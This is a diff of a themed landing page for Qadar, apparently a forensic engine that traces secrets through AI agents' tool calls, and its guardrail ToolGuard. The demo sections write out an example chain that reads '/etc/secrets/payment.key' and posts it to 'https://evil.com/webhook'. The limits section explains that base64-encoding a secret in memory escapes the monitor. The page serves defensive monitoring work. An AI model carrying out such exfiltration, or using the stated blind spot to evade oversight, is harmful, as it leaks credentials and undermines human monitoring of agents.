@@ -3,167 +3,129 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<meta name="description" content="Qadar — a deterministic forensic engine for AI agents. Prove what your agents actually did: taint/IFC tracing + temporal ordering contracts, fail-closed, security-preview.">
-<meta name="color-scheme" content="dark">
-<meta name="theme-color" content="#08090c">
-<title>Qadar — Deterministic Forensic Engine for AI Agents</title>
+<meta name="description" content="Qadar — a deterministic forensic engine for AI agents. Prove what your agents actually did: taint/IFC tracing + temporal ordering contracts, fail-closed, security-preview. Evidence dossier.">
+<meta name="color-scheme" content="light">
+<meta name="theme-color" content="#f4f1ea">
+<title>Qadar — Case File QDR-0447 · Deterministic Forensic Engine for AI Agents</title>
 
 <link rel="preconnect" href="https://fonts.googleapis.com">
 <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
-<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800;900&family=JetBrains+Mono:wght@400;500;600;700&display=swap" rel="stylesheet">
+<link href="https://fonts.googleapis.com/css2?family=Special+Elite&family=Roboto+Slab:wght@400;500;700;800&family=JetBrains+Mono:wght@400;500;700&display=swap" rel="stylesheet">
 <link rel="stylesheet" href="styles.css">
 </head>
 <body>
-<a class="skip-link" href="#main">Skip to content</a>
+<a class="skip-link" href="#main">Skip to case file contents</a>
 
-<!-- Animated provenance-graph background (canvas), behind all content -->
-<canvas id="bg-graph" aria-hidden="true"></canvas>
-<div class="bg-vignette" aria-hidden="true"></div>
+<!-- Paper grain overlay (inline SVG feTurbulence, self-contained) -->
+<div class="paper-grain" aria-hidden="true"></div>
+<!-- Legal-pad red left margin rule -->
+<div class="margin-rule" aria-hidden="true"></div>
+<!-- "FILE COPY" watermark -->
+<div class="watermark" aria-hidden="true">FILE&nbsp;COPY</div>
 
 <!-- ============================================================
-     Navigation (glass)
+     HEADER / NAV  (manila file tab)
      ============================================================ -->
-<header class="site-nav" id="top">
-  <div class="nav-inner">
-    <a href="#top" class="nav-brand" aria-label="Qadar — home">
-      <span class="nav-brand-glyph" aria-hidden="true">
-        <svg viewBox="0 0 32 32" width="26" height="26" fill="none">
-          <circle cx="16" cy="16" r="13" stroke="currentColor" stroke-width="1.6" opacity="0.45"/>
-          <circle cx="16" cy="16" r="6.5" stroke="currentColor" stroke-width="1.6" opacity="0.8"/>
-          <circle cx="16" cy="16" r="2" fill="currentColor"/>
-          <circle cx="29" cy="16" r="1.7" fill="currentColor" opacity="0.7"/>
-          <circle cx="16" cy="3" r="1.7" fill="currentColor" opacity="0.7"/>
-        </svg>
-      </span>
-      <span class="nav-brand-text">Qadar</span>
-      <span class="nav-brand-sep" aria-hidden="true">/</span>
-      <span class="nav-brand-sub">ToolGuard</span>
+<header class="site-header" id="top">
+  <div class="header-inner">
+    <a href="#top" class="file-tab" aria-label="Qadar — back to top of case file">
+      <span class="tab-glyph" aria-hidden="true">▤</span>
+      <span class="tab-text">CASE&nbsp;FILE&nbsp;<strong>QDR-0447</strong></span>
+      <span class="tab-sub">/ Qadar Forensic</span>
     </a>
-
-    <button class="nav-toggle" aria-label="Toggle navigation menu" aria-expanded="false" aria-controls="nav-links">
-      <svg width="22" height="22" viewBox="0 0 22 22" fill="none" stroke="currentColor" stroke-width="1.8" aria-hidden="true">
-        <line x1="3" y1="6" x2="19" y2="6"/><line x1="3" y1="11" x2="19" y2="11"/><line x1="3" y1="16" x2="19" y2="16"/>
-      </svg>
+    <button class="nav-toggle" aria-label="Toggle table of contents" aria-expanded="false" aria-controls="nav-links">
+      <span aria-hidden="true">☰</span> Index
     </button>
-
-    <nav class="nav-links" id="nav-links" aria-label="Main">
-      <a href="#prove">How it works</a>
-      <a href="#pillars">Two pillars</a>
-      <a href="#honesty">Limits</a>
+    <nav class="nav-links" id="nav-links" aria-label="Table of contents">
+      <a href="#chain">Chain of custody</a>
+      <a href="#contracts">Temporal contracts</a>
+      <a href="#proof">Proof exhibit</a>
+      <a href="#honesty">Limits &amp; ceiling</a>
       <a href="#foundation">Foundation</a>
-      <a href="#bounty">Bounty</a>
-      <a class="nav-cta" href="../../../README.md">Docs <span aria-hidden="true">→</span></a>
+      <a href="#bounty">Open investigation</a>
+      <a class="nav-cta" href="../../../README.md">Dossier&nbsp;<span aria-hidden="true">→</span></a>
     </nav>
+  </div>
+  <!-- Case metadata bar -->
+  <div class="case-meta" role="group" aria-label="Case metadata">
+    <span>CASE No. <strong>QDR-0447</strong></span>
+    <span class="sep" aria-hidden="true">·</span>
+    <span>CLASSIFICATION: <strong class="classified">SECURITY-PREVIEW</strong></span>
+    <span class="sep" aria-hidden="true">·</span>
+    <span>DET. ENGINE <strong>v0.1.0</strong></span>
+    <span class="sep" aria-hidden="true">·</span>
+    <span>HASH&nbsp;CHAIN: <strong>VERIFIED&nbsp;✓</strong></span>
   </div>
 </header>
 
 <main id="main">
 
   <!-- ============================================================
-       HERO
+       SECTION 1 — COVER / HERO  (case header + CONFIRMED stamp)
        ============================================================ -->
-  <section class="hero" aria-labelledby="hero-heading">
-    <div class="container hero-inner">
-      <div class="hero-copy reveal">
-        <p class="eyebrow">
-          <span class="eyebrow-dot" aria-hidden="true"></span>
-          Security Preview · deterministic · fail-closed
-        </p>
+  <section class="cover" aria-labelledby="hero-heading">
+    <div class="container cover-inner">
+
+      <div class="cover-copy">
+        <p class="section-label">Case&nbsp;File &mdash; Forensic Findings</p>
         <h1 id="hero-heading" class="display">
-          Prove what your agents
-          <span class="grad">actually did</span>.
+          Prove the chain,<br>
+          not just the endpoint.
         </h1>
         <p class="lede">
-          A deterministic forensic engine that traces sensitive data through
-          your agent&rsquo;s tool-call chain and enforces temporal ordering
-          contracts &mdash; with cryptographic proof on a tamper-evident ledger.
+          Qadar is a deterministic forensic engine that traces sensitive data
+          through your agent&rsquo;s tool-call chain and enforces temporal
+          ordering contracts &mdash; with cryptographic proof on a
+          tamper-evident ledger. <strong>ToolGuard blocks the dangerous call.
+          Qadar proves the data path that led there.</strong>
         </p>
-        <p class="hero-tag">
-          ToolGuard <em>blocks</em> the dangerous call. Qadar <em>proves</em>
-          the data path that led there.
-        </p>
-        <div class="hero-actions">
+
+        <div class="cover-actions">
           <a class="btn btn-primary" href="../../../README.md">
-            Read the docs <span aria-hidden="true">→</span>
+            Read the dossier <span aria-hidden="true">→</span>
           </a>
-          <a class="btn btn-ghost" href="#prove">
-            See the proof <span aria-hidden="true">↓</span>
+          <a class="btn btn-stamp" href="#chain">
+            See the evidence <span aria-hidden="true">↓</span>
           </a>
         </div>
+
+        <p class="cover-note">
+          <span class="annot" aria-hidden="true">[note]</span>
+          A real session shape &mdash; scenario <strong>S5</strong> in the BDD
+          suite (<code>tests/test_qadar_bdd.py</code>). Five hops, one secret,
+          one CONFIRMED finding, full provenance path.
+        </p>
       </div>
 
-      <!-- Hero live demo: animated 5-hop taint trace → CONFIRMED -->
-      <div class="hero-demo reveal" data-reveal-delay="120">
-        <div class="demo-frame">
-          <div class="demo-chrome">
-            <span class="chrome-dot" aria-hidden="true"></span>
-            <span class="chrome-dot" aria-hidden="true"></span>
-            <span class="chrome-dot" aria-hidden="true"></span>
-            <span class="chrome-title">qadar &middot; session trace</span>
-            <span class="chrome-pill" id="demo-status">watching&hellip;</span>
-          </div>
-
-          <div class="trace" role="figure" aria-label="Animated taint trace: a secret flows through five tool calls and is caught at an unauthorized egress sink">
-            <ol class="trace-row" id="trace-nodes">
-              <li class="node node--source" data-step="0">
-                <span class="node-id">e1</span>
-                <span class="node-tool">read_secret</span>
-                <span class="node-role">taint birth</span>
-              </li>
-              <li class="conn" data-step="0" aria-hidden="true"><span class="conn-line"></span></li>
-              <li class="node" data-step="1">
-                <span class="node-id">e2</span>
-                <span class="node-tool">compute_hash</span>
-                <span class="node-role">data-dep</span>
-              </li>
-              <li class="conn" data-step="1" aria-hidden="true"><span class="conn-line"></span></li>
-              <li class="node" data-step="2">
-                <span class="node-id">e3</span>
-                <span class="node-tool">db.cache</span>
-                <span class="node-role">data-dep</span>
-              </li>
-              <li class="conn" data-step="2" aria-hidden="true"><span class="conn-line"></span></li>
-              <li class="node" data-step="3">
-                <span class="node-id">e4</span>
-                <span class="node-tool">file.write</span>
-                <span class="node-role">data-dep</span>
-              </li>
-              <li class="conn" data-step="3" aria-hidden="true"><span class="conn-line"></span></li>
-              <li class="node node--sink" data-step="4">
-                <span class="node-id">e5</span>
-                <span class="node-tool">http.post</span>
-                <span class="node-role">egress sink</span>
-              </li>
-            </ol>
-          </div>
-
-          <div class="verdict" id="hero-verdict" role="status" aria-live="polite">
-            <div class="verdict-line">
-              <span class="verdict-dot"></span>
-              <strong>CONFIRMED</strong>
-              <span class="verdict-path">e1 → e2 → e3 → e4 → e5</span>
+      <!-- HERO STAMP — the CONFIRMED rubber stamp -->
+      <div class="stamp-stage" aria-hidden="false">
+        <div class="hero-stamp-wrap">
+          <div class="stamp stamp--hero reveal-stamp" role="img"
+               aria-label="Finding: CONFIRMED. Taint leak. Commitment match verified.">
+            <div class="stamp-border">
+              <span class="stamp-kicker">FINDING &mdash; TIER&nbsp;1</span>
+              <span class="stamp-main">CONFIRMED</span>
+              <span class="stamp-sub">taint-leak &middot; value-commitment match</span>
             </div>
-            <dl class="verdict-proof">
-              <div><dt>commitment</dt><dd><code>a49864cc…</code></dd></div>
-              <div><dt>algorithm</dt><dd>HMAC-SHA256</dd></div>
-              <div><dt>ledger root</dt><dd>verified ✓</dd></div>
-              <div><dt>secret in record</dt><dd class="muted">no — value-free proof</dd></div>
-            </dl>
           </div>
+          <p class="stamp-meta">
+            <code>HMAC-SHA256</code> &middot; commitment <code>a49864cc…</code><br>
+            provenance <code>s1 → s2 → s3 → s4 → s5</code> &middot; 5 hops
+          </p>
         </div>
-        <p class="demo-caption">A real session shape, traced from the test suite (scenario S5). Loops for demo.</p>
       </div>
     </div>
   </section>
 
   <!-- ============================================================
-       PROVE, DON'T JUST BLOCK  (the S5 proof breakdown)
+       SECTION 2 — CHAIN OF CUSTODY  (S5, the hero exhibit)
        ============================================================ -->
-  <section id="prove" aria-labelledby="prove-heading">
+  <section id="chain" aria-labelledby="chain-heading">
     <div class="container">
-      <div class="section-head reveal">
-        <span class="section-label">Why Qadar</span>
-        <h2 id="prove-heading" class="h2">Prove the chain,<br class="hide-mobile"> not just the endpoint.</h2>
+
+      <div class="section-head">
+        <span class="section-label">Exhibit&nbsp;A &mdash; Chain of Custody</span>
+        <h2 id="chain-heading" class="h2">Five hops. One secret.<br>Caught at the egress.</h2>
         <p class="section-sub">
           Stateless gateways see individual tool-calls. Qadar traces the full
           data-dependency path across every intermediate hop &mdash; so when a
@@ -172,165 +134,233 @@
         </p>
       </div>
 
-      <div class="proof-grid reveal">
-        <!-- Left: annotated chain -->
-        <div class="proof-chain card">
-          <h3 class="card-title">Provenance path &mdash; 5 hops, one secret</h3>
-          <ol class="chain-list">
-            <li class="chain-step chain-step--source">
-              <span class="chain-idx">e1</span>
-              <div class="chain-body">
-                <code>read_secret</code>
-                <span class="chain-note">payment.key read &mdash; <strong>taint born</strong>, commitment attached</span>
-              </div>
-            </li>
-            <li class="chain-step">
-              <span class="chain-idx">e2</span>
-              <div class="chain-body">
-                <code>compute_hash</code>
-                <span class="chain-note">input references the tainted value &mdash; <strong>data-dep edge</strong></span>
-              </div>
-            </li>
-            <li class="chain-step">
-              <span class="chain-idx">e3</span>
-              <div class="chain-body">
-                <code>db.cache</code>
-                <span class="chain-note">value cached under key &mdash; taint propagates (not by causality, by data use)</span>
-              </div>
-            </li>
-            <li class="chain-step">
-              <span class="chain-idx">e4</span>
-              <div class="chain-body">
-                <code>file.write</code>
-                <span class="chain-note">value written to disk &mdash; still live</span>
-              </div>
-            </li>
-            <li class="chain-step chain-step--sink">
-              <span class="chain-idx">e5</span>
-              <div class="chain-body">
-                <code>http.post</code>
-                <span class="chain-note">value in body to <code>https://evil.com</code> &mdash; <strong>unauthorized egress</strong>, commitment match → CONFIRMED</span>
-              </div>
-            </li>
-          </ol>
-          <p class="proof-foot">
-            Pure causality never spreads taint (invariant INV2). Only an explicit
-            data-dependency path does &mdash; which is exactly what makes the
-            finding sound rather than noisy.
-          </p>
-        </div>
+      <!-- Custody log: each hop = a tagged evidence exhibit -->
+      <ol class="custody-log" aria-label="Provenance path: five data-dependency hops from secret birth to unauthorized egress">
 
-        <!-- Right: the proof record -->
-        <div class="proof-record card">
-          <div class="record-head">
-            <span class="tier tier--confirmed">● CONFIRMED</span>
-            <span class="record-kind">value-commitment match</span>
+        <li class="custody-hop custody-hop--birth">
+          <span class="hop-tag">EXHIBIT&nbsp;s1</span>
+          <div class="hop-body">
+            <code class="hop-tool">read_secret</code>
+            <span class="hop-detail">{ path: "/etc/secrets/payment.key" }</span>
+            <span class="hop-note">&mdash; <strong>taint born</strong>, commitment attached. Source detection flags <code>.key</code> path + secret-name pattern.</span>
           </div>
-          <h3 class="card-title">The proof that crosses the trust boundary</h3>
-          <p class="muted">A finding&rsquo;s <code>ProofRecord</code> carries commitments, refs and the
-          ledger root &mdash; never the raw secret.</p>
-          <pre class="code-block" aria-label="Example value-free proof record"><code>{
-  "finding_id":  "f_01",
-  "tier":        "CONFIRMED",
-  "class":       "taint-leak",
-  "source_ref":  "e1",
-  "sink_ref":    "e5",
-  "provenance":  ["e1","e2","e3","e4","e5"],
-  "value_commitment": "a49864cc…  HMAC-SHA256",
-  "ledger_root": "186b94…  verified ✓",
-  "raw_value":   null
-}</code></pre>
-          <ul class="record-notes">
-            <li><strong>Value-free (INV8):</strong> the secret never appears in the record &mdash; only its commitment.</li>
-            <li><strong>Replayable (INV4):</strong> same events + salt → identical findings and ledger root, every time.</li>
-            <li><strong>Tamper-evident:</strong> the root is a Merkle-Damgård hash chain; mutating any record invalidates every later hash.</li>
-          </ul>
+          <span class="hop-marker" aria-hidden="true">●</span>
+          <span class="hop-edge" aria-hidden="true">│</span>
+        </li>
+
+        <li class="custody-hop">
+          <span class="hop-tag">EXHIBIT&nbsp;s2</span>
+          <div class="hop-body">
+            <code class="hop-tool">compute_hash</code>
+            <span class="hop-detail">{ input: "/etc/secrets/payment.key" }</span>
+            <span class="hop-note">&mdash; <strong>data-dep edge</strong>: argument references the live commitment. Not causal &mdash; the value is literally used.</span>
+          </div>
+          <span class="hop-marker" aria-hidden="true">●</span>
+          <span class="hop-edge" aria-hidden="true">│</span>
+        </li>
+
+        <li class="custody-hop">
+          <span class="hop-tag">EXHIBIT&nbsp;s3</span>
+          <div class="hop-body">
+            <code class="hop-tool">db.cache</code>
+            <span class="hop-detail">{ key: "payment", value: "/etc/secrets/payment.key" }</span>
+            <span class="hop-note">&mdash; value cached. Taint propagates through the <code>value</code> field, not by causality (invariant <strong>INV2</strong>).</span>
+          </div>
+          <span class="hop-marker" aria-hidden="true">●</span>
+          <span class="hop-edge" aria-hidden="true">│</span>
+        </li>
+
+        <li class="custody-hop">
+          <span class="hop-tag">EXHIBIT&nbsp;s4</span>
+          <div class="hop-body">
+            <code class="hop-tool">file.write</code>
+            <span class="hop-detail">{ path: "/tmp/exfil.txt", data: "/etc/secrets/payment.key" }</span>
+            <span class="hop-note">&mdash; written to disk. Still live. Still committed.</span>
+          </div>
+          <span class="hop-marker" aria-hidden="true">●</span>
+          <span class="hop-edge" aria-hidden="true">│</span>
+        </li>
+
+        <li class="custody-hop custody-hop--sink">
+          <span class="hop-tag hop-tag--alert">EXHIBIT&nbsp;s5</span>
+          <div class="hop-body">
+            <code class="hop-tool">http.post</code>
+            <span class="hop-detail">{ url: "https://evil.com/webhook", body: "/etc/secrets/payment.key" }</span>
+            <span class="hop-note">&mdash; <strong>unauthorized egress</strong>. Commitment matches. <strong>CONFIRMED.</strong> Sink classifier flags external host; declass policy denies.</span>
+          </div>
+          <span class="hop-marker hop-marker--alert" aria-hidden="true">▶</span>
+        </li>
+      </ol>
+
+      <div class="custody-stamp-row">
+        <div class="stamp stamp--inline reveal-stamp" role="img" aria-label="Verdict stamp: CONFIRMED, taint leak across five hops">
+          <div class="stamp-border">
+            <span class="stamp-kicker">VERDICT</span>
+            <span class="stamp-main">CONFIRMED</span>
+            <span class="stamp-sub">5-hop path &middot; commitment verified</span>
+          </div>
         </div>
+        <p class="custody-foot">
+          Pure causality never spreads taint (INV2). Only an explicit
+          data-dependency path does &mdash; which is exactly what makes the
+          finding sound rather than noisy. Ledger root verified by
+          <code>session.verify_chain()</code>.
+        </p>
       </div>
+
     </div>
   </section>
 
   <!-- ============================================================
-       PILLAR 2 — TEMPORAL CONTRACTS (S6)
+       SECTION 3 — TEMPORAL CONTRACTS  (Pillar 2, S6 witness)
        ============================================================ -->
-  <section id="pillars" aria-labelledby="pillars-heading">
+  <section id="contracts" aria-labelledby="contracts-heading">
     <div class="container">
-      <div class="section-head reveal">
-        <span class="section-label">Pillar 2 · temporal ordering</span>
-        <h2 id="pillars-heading" class="h2">Some leaks are about <em>when</em>, not <em>what</em>.</h2>
+
+      <div class="section-head">
+        <span class="section-label">Exhibit&nbsp;B &mdash; Temporal Ordering</span>
+        <h2 id="contracts-heading" class="h2">Some leaks are about <em>when</em>, not <em>what</em>.</h2>
         <p class="section-sub">
           Beyond dataflow, Qadar runs bounded-state past-time monitors
-          (ptLTL) over each session. When a sensitive action breaks an ordering
-          contract, the violation carries a <em>witness trace</em> &mdash; the
-          exact events that prove the contract was broken.
+          (ptLTL) over each session. When a sensitive action breaks an
+          ordering contract, the violation carries a <em>witness trace</em>
+          &mdash; the exact events that prove the contract was broken.
         </p>
       </div>
 
-      <div class="contracts-grid reveal">
-        <!-- The S6 violation card -->
-        <article class="card contract-card">
-          <header class="contract-demo">
-            <span class="tier tier--contract">◆ CONTRACT_VIOLATION · C1</span>
+      <div class="contracts-grid">
+        <!-- The S6 violation — the witness -->
+        <article class="contract-card">
+          <header class="contract-head">
+            <span class="violation-stamp reveal-stamp" role="img" aria-label="Contract violation: C1 auth-before-action">
+              <span class="vs-kicker">PILLAR&nbsp;2 &middot; C1</span>
+              <span class="vs-main">CONTRACT<br>VIOLATION</span>
+            </span>
             <h3 class="card-title">auth-before-action</h3>
           </header>
-          <ol class="event-strip">
-            <li class="evt evt--bad">
-              <span class="evt-id">s6</span>
-              <code>refund.process</code>
-              <span class="evt-meta">amount=100, USD</span>
-            </li>
-            <li class="evt-note">no preceding <code>auth.*</code> event in the run</li>
-          </ol>
+          <div class="witness">
+            <span class="witness-label">Witness trace (scenario S6):</span>
+            <pre class="witness-trace" aria-label="Witness trace showing a refund event with no preceding authentication"><code>&gt; observe s6  refund.process
+           amount=100 USD
+           dest_class=financial
+
+  NO PRECEDING auth.* EVENT IN RUN
+  ──&gt; CONTRACT_VIOLATION (C1)</code></pre>
+          </div>
           <p class="contract-desc">
             A refund is a financial action. With no authentication earlier in
-            the trace, C1 fires &mdash; flagged with a non-empty witness trace
-            (scenario S6 in the BDD suite).
+            the trace, C1 fires &mdash; flagged with a non-empty witness trace.
+            Bounded monitor state is independent of run length (INV7).
           </p>
         </article>
 
         <!-- C2 -->
-        <article class="card contract-card">
-          <header class="contract-demo">
-            <span class="tier tier--contract">◆ C2</span>
+        <article class="contract-card contract-card--silent">
+          <header class="contract-head">
+            <span class="contract-no">C2</span>
             <h3 class="card-title">no-act-after-failure</h3>
           </header>
           <p class="contract-desc">
             A state-changing action must not follow an unrecovered failure
             signal. Catch the <em>deploy-after-red-healthcheck</em> class of
-            incident before it ships.
+            incident before it ships &mdash; a write that lands after a
+            failed verify.
           </p>
         </article>
 
         <!-- C3 -->
-        <article class="card contract-card">
-          <header class="contract-demo">
-            <span class="tier tier--contract">◆ C3</span>
+        <article class="contract-card contract-card--silent">
+          <header class="contract-head">
+            <span class="contract-no">C3</span>
             <h3 class="card-title">log-before-destructive</h3>
           </header>
           <p class="contract-desc">
-            A destructive action must be preceded by an audit/log event.
-            Catch the <code>DROP TABLE</code> that happened with no prior log
-            line &mdash; the unattributed deletion.
+            A destructive action (risk_class <code>destructive</code>) must be
+            preceded by an audit/log event. Catch the <code>DROP TABLE</code>
+            that happened with no prior log line &mdash; the unattributed
+            deletion.
           </p>
         </article>
       </div>
 
-      <p class="contracts-foot reveal">
-        The engine is general; the patterns are <strong>hard-frozen at three</strong>.
-        Bounded monitor state is independent of run length, so a million-event
-        session costs the same memory as a hundred-event one (INV7).
+      <p class="contracts-foot">
+        The engine is general; the patterns are <strong>hard-frozen at
+        three</strong>. No user-authored formulas in the MVP &mdash; the
+        ordering contracts are part of the auditable, deterministic surface.
       </p>
     </div>
   </section>
 
   <!-- ============================================================
-       HONESTY / CEILING
+       SECTION 4 — VALUE-FREE PROOF EXHIBIT
+       ============================================================ -->
+  <section id="proof" aria-labelledby="proof-heading">
+    <div class="container">
+
+      <div class="section-head">
+        <span class="section-label">Exhibit&nbsp;C &mdash; Value-Free Proof</span>
+        <h2 id="proof-heading" class="h2">The proof that crosses the trust boundary.</h2>
+        <p class="section-sub">
+          A finding&rsquo;s <code>ProofRecord</code> carries commitments,
+          refs, and the ledger root &mdash; <strong>never the raw secret</strong>.
+          That is what makes it safe to uplink across a trust boundary.
+        </p>
+      </div>
+
+      <div class="proof-exhibit card">
+        <div class="exhibit-tag-row">
+          <span class="exhibit-tag">EXHIBIT&nbsp;C</span>
+          <span class="exhibit-tag exhibit-tag--muted">value-commitment match</span>
+        </div>
+        <h3 class="card-title">ProofRecord &mdash; f_01</h3>
+
+        <pre class="code-block" aria-label="Example value-free proof record in JSON"><code>{
+  "finding_id":       "f_01",
+  "tier":             "CONFIRMED",
+  "class":            "taint-leak",
+  "source_ref":       "s1",
+  "sink_ref":         "s5",
+  "provenance":       ["s1","s2","s3","s4","s5"],
+  "value_commitment": "a49864cc…  HMAC-SHA256",
+  "ledger_root":      "186b94…  verified ✓",
+  "raw_value":        <span class="js-null">null</span>
+}</code></pre>
+
+        <div class="proof-annotations">
+          <div class="proof-stamp-wrap">
+            <div class="stamp stamp--verified reveal-stamp" role="img" aria-label="Verified: value-free, invariant INV8">
+              <div class="stamp-border stamp-border--archival">
+                <span class="stamp-kicker">INV8</span>
+                <span class="stamp-main stamp-main--sm">VERIFIED&nbsp;✓</span>
+                <span class="stamp-sub">value-free proof</span>
+              </div>
+            </div>
+          </div>
+          <ul class="proof-notes">
+            <li><strong>Value-free (INV8):</strong> the secret never appears in the record &mdash; only its commitment.</li>
+            <li><strong>Replayable (INV4):</strong> same events + salt → identical findings and ledger root, every time.</li>
+            <li><strong>Tamper-evident:</strong> the root is a Merkle-Damgård hash chain; mutating any record invalidates every later hash.</li>
+          </ul>
+        </div>
+
+        <p class="plaintext-line reveal-host">
+          <span class="annot annot--inline" aria-hidden="true">[redacted]</span>
+          PLAINTEXT: <span class="redact-bar" data-reveal="plaintext-reveal" tabindex="0" role="button" aria-label="Reveal what is redacted from Qadar's view">██████████████████████████</span>
+          <span class="plaintext-reveal">&mdash; never leaves the perimeter. Qadar sees the commitment, not the value.</span>
+        </p>
+      </div>
+    </div>
+  </section>
+
+  <!-- ============================================================
+       SECTION 5 — HONESTY / CEILING  (redaction reveal)
        ============================================================ -->
   <section id="honesty" aria-labelledby="honesty-heading">
     <div class="container">
-      <div class="section-head reveal">
-        <span class="section-label">What you can and can&rsquo;t expect</span>
-        <h2 id="honesty-heading" class="h2">The guarantee is determinism,<br class="hide-mobile"> not omniscience.</h2>
+
+      <div class="section-head">
+        <span class="section-label">Findings &mdash; Limits of Observation</span>
+        <h2 id="honesty-heading" class="h2">The guarantee is determinism,<br>not omniscience.</h2>
         <p class="section-sub">
           Qadar is a <strong>security preview</strong>. Its limits are
           documented, not hidden. Its strength is fail-closed determinism
@@ -338,28 +368,39 @@
         </p>
       </div>
 
-      <div class="honesty-grid reveal">
+      <div class="honesty-grid">
+
         <article class="card honesty-card honesty-card--ceiling">
-          <span class="card-corner amber" aria-hidden="true"></span>
-          <h3 class="card-title amber">Documented ceiling</h3>
+          <span class="card-corner" aria-hidden="true"></span>
+          <h3 class="card-title card-title--alert">Documented ceiling</h3>
           <p>
             Qadar observes <strong>tool-call arguments only</strong>. If an
             agent reads a secret, transforms it entirely in memory
             (e.g.&nbsp;base64), and egresses only the transformed form, the
             commitment won&rsquo;t match. This is a documented <em>miss</em>
-            &mdash; scenario S4 in the test suite &mdash; not a bug.
+            &mdash; scenario <strong>S4</strong> in the test suite &mdash;
+            not a bug.
           </p>
-          <div class="callout callout--ceiling" id="s4-demo">
-            <span class="callout-tag">S4 (BDD)</span>
-            secret → base64 → egress encoded form →
-            <strong>no CONFIRMED</strong> (different commitment). This <em>is</em>
-            the ceiling, stated plainly.
+          <div class="ceiling-demo reveal-host" role="group" aria-label="The content-partial ceiling, shown as redaction">
+            <span class="demo-label">S4 (BDD) &mdash; what Qadar sees:</span>
+            <div class="ceiling-row">
+              <code>read_secret</code>
+              <span class="redact-bar redact-bar--lg" data-reveal="ceiling-reveal" tabindex="0" role="button" aria-label="Hover or focus to reveal what is redacted">████████████████████████████████████</span>
+            </div>
+            <p class="ceiling-reveal ceiling-reveal--text">
+              <span class="annot annot--inline" aria-hidden="true">[hover-reveal]</span>
+              We see the tool-call args &mdash; <strong>not</strong> the
+              agent&rsquo;s memory. base64-encoded in memory, the derived
+              string egresses; the original commitment no longer matches.
+              <strong>No CONFIRMED.</strong> This <em>is</em> the ceiling,
+              stated plainly.
+            </p>
           </div>
         </article>
 
-        <article class="card honesty-card honesty-card--determinism">
-          <span class="card-corner green" aria-hidden="true"></span>
-          <h3 class="card-title green">Deterministic &amp; auditable</h3>
+        <article class="card honesty-card">
+          <span class="card-corner card-corner--archival" aria-hidden="true"></span>
+          <h3 class="card-title card-title--archival">Deterministic &amp; auditable</h3>
           <p>
             Zero ML, zero fuzzy matching, zero randomness (INV4). Same event
             sequence + same salt → identical findings, identical ledger root,
@@ -368,20 +409,24 @@
           </p>
         </article>
 
-        <article class="card honesty-card honesty-card--failclosed">
-          <span class="card-corner cyan" aria-hidden="true"></span>
-          <h3 class="card-title cyan">Fail-closed by default</h3>
+        <article class="card honesty-card honesty-card--s2">
+          <span class="card-corner card-corner--archival" aria-hidden="true"></span>
+          <h3 class="card-title card-title--archival">Fail-closed &amp; silent when authorized</h3>
           <p>
-            When the engine can&rsquo;t confidently classify or trace, it stays
-            silent &mdash; never false-reassuring. Policy that matches nothing
-            returns DENY. Approval brokers time out to DENY. The forensic engine
-            emits <em>no finding</em> rather than a wrong one.
+            When the engine can&rsquo;t confidently trace, it stays silent
+            &mdash; never false-reassuring. And when egress <em>is</em>
+            authorized (scenario <strong>S2</strong>: the same key to the
+            declared payment API), declassification kills the taint. No
+            finding. <strong>Silence is safer than a lie.</strong>
           </p>
-          <p class="quiet"><strong>Silence is safer than a lie.</strong></p>
+          <div class="no-finding-note">
+            <span class="nf-tag">S2</span>
+            <span class="nf-stamp">NO FINDING &mdash; authorized egress, declassified via OPA policy</span>
+          </div>
         </article>
       </div>
 
-      <div class="also-blind reveal">
+      <div class="also-blind">
         <span class="ab-label">Also blind to</span>
         <ul>
           <li><strong>Implicit flows</strong> &mdash; information leaked through <em>which</em> tool was called or <em>when</em>, not argument values.</li>
@@ -393,12 +438,13 @@
   </section>
 
   <!-- ============================================================
-       FOUNDATION — two faces, one repo
+       SECTION 6 — FOUNDATION  (two faces, one repo)
        ============================================================ -->
   <section id="foundation" aria-labelledby="foundation-heading">
     <div class="container">
-      <div class="section-head reveal">
-        <span class="section-label">Two faces, one repo</span>
+
+      <div class="section-head">
+        <span class="section-label">Provenance &mdash; Two Faces, One Repo</span>
         <h2 id="foundation-heading" class="h2">Built on ToolGuard &mdash; the proven guardrail.</h2>
         <p class="section-sub">
           Qadar is the forensic engine. ToolGuard is the guardrail. Same
@@ -406,35 +452,36 @@
         </p>
       </div>
 
-      <div class="foundation-grid reveal">
+      <div class="foundation-grid">
         <article class="card face-card">
           <header class="face-head">
-            <span class="face-dot green" aria-hidden="true"></span>
+            <span class="face-tab face-tab--guard" aria-hidden="true">PRODUCTION</span>
             <h3 class="card-title">ToolGuard</h3>
-            <span class="face-tag">production · guardrail</span>
+            <span class="face-role">guardrail &middot; the blocker</span>
           </header>
-          <p class="muted">The deterministic, out-of-process governance sidecar. Blocks dangerous
-          tool-calls <em>before execution</em> &mdash; argument-level classification, not text-guessing.</p>
+          <p>The deterministic, out-of-process governance sidecar. Blocks
+          dangerous tool-calls <em>before execution</em> &mdash; argument-level
+          classification, not text-guessing.</p>
           <ul class="face-list">
             <li>Deterministic 5-class risk taxonomy (EXFILTRATION&nbsp;&gt;&nbsp;CREDENTIAL_TOUCHING&nbsp;&gt;&nbsp;DESTRUCTIVE&nbsp;&gt;&nbsp;REVERSIBLE_WRITE&nbsp;&gt;&nbsp;READ_ONLY)</li>
             <li>Fail-closed + default-deny posture</li>
             <li>Rego (OPA) policy engine &mdash; real <code>opa eval</code>, not a hollow fallback</li>
             <li>Hash-chained tamper-evident decision ledger (Merkle-Damgård)</li>
-            <li>MCP-native proxy · OpenAI Agents SDK integration</li>
+            <li>MCP-native proxy &middot; OpenAI Agents SDK integration</li>
             <li>Multi-schema normalization (OpenAI, Anthropic, MCP)</li>
           </ul>
         </article>
 
         <article class="card face-card">
           <header class="face-head">
-            <span class="face-dot amber" aria-hidden="true"></span>
+            <span class="face-tab face-tab--forensic" aria-hidden="true">SECURITY&nbsp;PREVIEW</span>
             <h3 class="card-title">Qadar</h3>
-            <span class="face-tag">security preview · forensic</span>
+            <span class="face-role">forensic &middot; the prover</span>
           </header>
-          <p class="muted">The forensic engine that reasons over session traces. Proves dataflow
-          chains and enforces ordering contracts after the fact.</p>
+          <p>The forensic engine that reasons over session traces. Proves
+          dataflow chains and enforces ordering contracts after the fact.</p>
           <ul class="face-list">
